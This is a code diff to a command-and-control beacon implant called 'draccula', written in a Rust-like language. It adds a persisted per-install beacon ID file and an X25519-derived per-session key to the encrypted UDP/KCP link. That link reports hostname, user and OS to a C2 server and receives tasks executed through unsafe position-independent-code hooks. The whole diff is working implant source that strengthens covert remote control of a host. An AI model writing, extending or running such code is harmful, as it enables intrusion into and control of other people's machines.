@@ -437,6 +437,78 @@ fn jitter_add(base_ms: u64, jitter_pct: u64) -> u64 needs { std.sys.Random } fai
     base_ms + extra
 }
 
+// Stable per-install beacon identity: a random 16-byte seed persisted under the
+// temp directory (or `--id <seed>`), so cloned VMs no longer share a beacon id.
+fn instance_seed(id_arg: str) -> Vec<u8> needs { std.sys.Fs, std.sys.Env, std.sys.Random } {
+    if id_arg.len() > 0 {
+        return std.bytes.of_str(id_arg)
+    }
+    let tmp = match std.sys.Env.var("TMPDIR") {
+        .Some(v) => v,
+        .None => std.sys.Env.var("TEMP") ?? "/tmp",
+    }
+    let path = "$tmp/.draccula-beacon-id"
+    let existing = read_text_opt(path) ?? ""
+    let t = existing.trim()
+    if t.len() >= 16 {
+        return std.bytes.of_str(t)
+    }
+    let r = std.sys.Random.bytes(16) catch { std.os.Errno { .. } => Vec.new<u8>() }
+    let hex = std.enc.hex_str(r.view_of())
+    let _ = write_file(path, std.bytes.of_str("$hex\n"))
+    std.bytes.of_str(hex)
+}
+
+// One beacon run's enrollment link: PSK key for Hello/HelloAck, then a per-session
+// key derived from X25519(beacon_sk, server_pub) for everything after.
+struct Link {
+    session_id: u64,
+    psk: c2.wire.Session,
+    sess: Option<c2.wire.Session>,
+    sk: [u8; 32],
+    pk: [u8; 32],
+    established: bool,
+}
+
+fn new_link(psk: str) -> Link needs { std.sys.Random } fails { std.os.Errno } {
+    let sid = c2.wire.random_u64()?
+    let (sk, pk) = c2.wire.gen_keypair()?
+    Link {
+        session_id: sid,
+        psk: c2.wire.Session.new(sid, c2.wire.derive_psk_key(psk, sid)),
+        sess: .None,
+        sk,
+        pk,
+        established: false,
+    }
+}
+
+fn link_open(mut link: Link, packet: [u8]) -> Option<Vec<u8>> {
+    if link.established {
+        let sess = match link.sess {
+            .Some(s) => s,
+            .None => return .None,
+        }
+        let p = sess.unpack(packet)
+        link.sess = .Some(sess)
+        return p
+    }
+    link.psk.unpack(packet)
+}
+
+fn link_pack(mut link: Link, plain: [u8]) -> Vec<u8> {
+    if link.established {
+        let sess = match link.sess {
+            .Some(s) => s,
+            .None => return Vec.new<u8>(),
+        }
+        let pkt = sess.pack(plain)
+        link.sess = .Some(sess)
+        return pkt
+    }
+    link.psk.pack(plain)
+}
+
 fn report_error(text: str) -> bool needs { std.sys.Stdio } {
     let ok = std.sys.Stdio.write_out(std.bytes.of_str("beacon: $text\n")) catch { std.sys.IoError { .. } => return false }
     let _ = ok
@@ -467,16 +539,12 @@ fn run() needs { std.sys.Host, std.Unsafe, PicMem, PicCall } fails { std.sys.IoE
     let hostname = get_hostname()
     let username = get_user()
     let oa = get_os_arch()
-    let seed = if id_seed_arg.len() > 0 {
-        id_seed_arg
-    } else {
-        let mid = read_text_opt("/etc/machine-id") ?? ""
-        "$hostname:${mid.trim()}"
-    }
-    let beacon_id = c2.wire.session_from(psk, "beacon:$seed")
-    // fresh session id each run so KCP sequence state starts clean
-    let session_id = c2.wire.random_u64()?
-    let conv = (session_id & 0xFFFF_FFFFu64).to_u32()
+    let seed = instance_seed(id_seed_arg)
+    let beacon_id = c2.wire.session_id_from(seed.view_of(), "draccula-beacon-v1")
+    // fresh session id + ephemeral X25519 keypair each run so KCP sequence state
+    // starts clean and every session gets its own key
+    let link = new_link(psk)?
+    let conv = (link.session_id & 0xFFFF_FFFFu64).to_u32()
 
     let srv = std.sys.SocketAddr.parse(server_addr)?
     let fd = std.sys.bind_udp(std.sys.SocketAddr.parse("0.0.0.0:0")?)?
@@ -496,6 +564,7 @@ fn run() needs { std.sys.Host, std.Unsafe, PicMem, PicCall } fails { std.sys.IoE
         info: get_info(),
         sleep_ms: sleep_ms.to_u32(),
         jitter: jitter_pct.to_u8(),
+        pub_key: link.pk,
     }
     let _ = c2.kcp.send(mut kcp, c2.msg.encode_hello(hello))
 
@@ -515,10 +584,8 @@ fn run() needs { std.sys.Host, std.Unsafe, PicMem, PicCall } fails { std.sys.IoE
             rx.clear()
             let info = std.sys.Net.recv_from(fd, mut rx, 2048) catch { std.sys.IoError { .. } => break }
             let pkt = rx.view_of()[0..info.len]
-            if c2.wire.unpack(psk, pkt) is .Some(p) {
-                if p.0 == session_id {
-                    c2.kcp.input(mut kcp, p.1.view_of(), now)
-                }
+            if link_open(mut link, pkt) is .Some(plain) {
+                c2.kcp.input(mut kcp, plain.view_of(), now)
             }
         }
         // process received KCP messages
@@ -546,7 +613,19 @@ fn run() needs { std.sys.Host, std.Unsafe, PicMem, PicCall } fails { std.sys.IoE
             }
             for m in ready {
                 match m {
-                    c2.msg.Message.HelloAck(_) => { got_ack = true },
+                    c2.msg.Message.HelloAck(a) => {
+                        got_ack = true
+                        if !link.established {
+                            match c2.wire.shared_secret(link.sk, a.server_pub) {
+                                .Some(shared) => {
+                                    let key = c2.wire.session_key(shared, link.pk, a.server_pub, link.session_id)
+                                    link.sess = .Some(c2.wire.Session.new(link.session_id, key))
+                                    link.established = true
+                                },
+                                .None => { },
+                            }
+                        }
+                    },
                     c2.msg.Message.Config(_) => { },
                     c2.msg.Message.Task(t) => {
                         let op = t.op
@@ -579,10 +658,11 @@ fn run() needs { std.sys.Host, std.Unsafe, PicMem, PicCall } fails { std.sys.IoE
         }
         let dead_after = sleep_ms * 2u64 + 8_000u64
         if now64 > last_msg + dead_after {
-            // server unreachable / restarted: start a fresh KCP session and re-announce
-            session_id = c2.wire.random_u64()?
-            conv = (session_id & 0xFFFF_FFFFu64).to_u32()
+            // server unreachable / restarted: new KCP session, keypair, and re-announce
+            link = new_link(psk)?
+            conv = (link.session_id & 0xFFFF_FFFFu64).to_u32()
             kcp = c2.kcp.Kcp.new(conv)
+            hello.pub_key = link.pk
             got_ack = false
             last_msg = now64
             last_hello = now64
@@ -603,7 +683,7 @@ fn run() needs { std.sys.Host, std.Unsafe, PicMem, PicCall } fails { std.sys.IoE
         // flush KCP
         let outs = c2.kcp.update(mut kcp, now)
         for d in outs {
-            let pkt = c2.wire.pack(psk, session_id, d.view_of()) catch { std.os.Errno { .. } => Vec.new<u8>() }
+            let pkt = link_pack(mut link, d.view_of())
             if pkt.len() > 0 {
                 let _ = std.sys.Net.send_to(fd, srv, pkt) catch { std.sys.IoError { .. } => 0u64 }
             }
